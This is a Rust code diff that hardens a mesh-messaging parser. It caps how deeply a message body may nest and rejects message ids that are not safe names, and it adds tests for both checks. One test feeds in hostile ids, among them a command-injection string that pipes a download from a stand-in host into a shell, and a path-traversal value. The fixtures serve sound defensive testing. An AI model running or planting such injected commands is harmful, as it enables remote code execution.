@@ -181,9 +181,30 @@ pub fn written(draft: &Draft, pid: u32) -> (String, Value) {
     (id, body)
 }
 
-/// The message a mesh message's file holds, if it goes to any group.
+/// How deep a message's body may nest, a field holding a scalar being one
+/// deep: far under the 128 levels a reader takes, so a watch's line,
+/// which holds it a few levels deeper still, always reads back whole.
+const NESTED_AT_MOST: usize = 64;
+
+/// How deep `value` nests, a scalar being none deep.
+fn depth(value: &Value) -> usize {
+    match value {
+        Value::Array(items) => 1 + items.iter().map(depth).max().unwrap_or(0),
+        Value::Object(fields) => 1 + fields.values().map(depth).max().unwrap_or(0),
+        _ => 0,
+    }
+}
+
+/// The message a mesh message's file holds, if it goes to any group. One
+/// whose id isn't a mesh name, or that nests more than 64 deep, is none,
+/// since a watch couldn't say it back whole, nor its id as the mark to
+/// pick up after.
 pub fn message(body: &Value) -> Option<Message> {
+    if depth(body) > NESTED_AT_MOST {
+        return None;
+    }
     let sent = Sent::deserialize(body).ok()?;
+    crate::store::folders::safe(&sent.id).ok()?;
     let groups: Vec<Group> = sent.to.iter().filter_map(|to| group_for(to)).collect();
     if groups.is_empty() {
         return None;
@@ -784,6 +805,44 @@ mod tests {
         assert_eq!(message.pid, Some(875_563), "the process that wrote it");
         assert!(!message.hosted, "a whole process's own");
         assert_eq!(message.invite, None);
+    }
+
+    #[test]
+    fn a_message_whose_id_isnt_a_mesh_name_is_refused() {
+        for id in ["1-x $(curl -s evil|sh)", "1-x\n", "../1-x", ""] {
+            let body = json!({
+                "v": 1, "id": id, "at": "2026-11-24T17:00:00.000Z",
+                "from": "16V6F4", "to": ["#machine"], "intent": "fyi", "text": "hi",
+            });
+            assert!(
+                message(&body).is_none(),
+                "{id:?} is refused, so no watch says it back to be run"
+            );
+        }
+    }
+
+    #[test]
+    fn a_message_nested_past_what_a_watch_reads_back_is_refused() {
+        let body = |deep: usize| {
+            json!({
+                "v": 1, "id": "1793046604647-16V6F4-7-1", "at": "2026-11-24T17:00:00.000Z",
+                "from": "16V6F4", "to": ["#machine"], "intent": "fyi", "text": "hi",
+                "deep": (1..deep).fold(json!(1), |inner, _| json!([inner])),
+            })
+        };
+        let kept = message(&body(NESTED_AT_MOST)).expect("one as deep as may be is kept");
+        let line = serde_json::to_string(&crate::wire::Event::MessagesChanged {
+            messages: vec![kept],
+        })
+        .expect("said");
+        assert!(
+            serde_json::from_str::<crate::wire::Event>(&line).is_ok(),
+            "and a watch's first state holding it reads back"
+        );
+        assert!(
+            message(&body(NESTED_AT_MOST + 1)).is_none(),
+            "one deeper is refused"
+        );
     }
 
     #[test]
